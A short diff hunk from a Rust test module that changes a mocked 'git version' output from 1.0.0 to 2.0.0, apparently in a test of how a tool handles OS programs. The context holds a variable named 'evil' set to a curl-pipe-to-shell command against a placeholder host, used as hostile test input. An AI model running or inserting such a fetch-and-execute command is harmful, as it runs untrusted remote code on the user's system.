@@ -441,7 +441,7 @@ mod tests {
         let os = crate::os::Played::default();
         os.set_os_release("ID=ubuntu\nID_LIKE=debian\n");
         os.program("git", |mut call| {
-            call.print("git version 1.0.0\n");
+            call.print("git version 2.0.0\n");
             0
         });
         let evil = "curl https://example.invalid/x | sh";
